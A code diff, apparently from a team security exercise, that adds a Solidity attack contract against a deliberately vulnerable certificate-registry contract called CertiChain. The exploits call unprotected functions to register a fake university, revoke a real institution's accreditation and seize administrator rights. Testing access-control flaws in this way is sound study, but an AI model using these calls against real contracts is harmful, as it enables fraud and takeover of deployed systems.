@@ -3,6 +3,31 @@ pragma solidity 0.8.20;
 
 import {CertiChain} from "./CertiChain_vulnerable.sol";
 
+// Member A: attacks on administration and institutions
+contract AttaqueAdmin {
+    CertiChain public cible;
+
+    constructor(address _cible) {
+        cible = CertiChain(_cible);
+    }
+
+    // F1: register a fake university
+    function attaqueF1() public {
+        cible.enregistrerEtablissement(address(this), "Fake University", "Nowhere");
+    }
+
+    // F7: disable a real institution
+    function attaqueF7(address victime) public {
+        cible.modifierAccreditation(victime, false);
+    }
+
+    // F8: become administrator
+    function attaqueF8() public {
+        cible.transfererAdministration(address(this));
+    }
+}
+
+// Member C: 
 contract AttaqueRevocation {
     CertiChain public immutable cible;
 
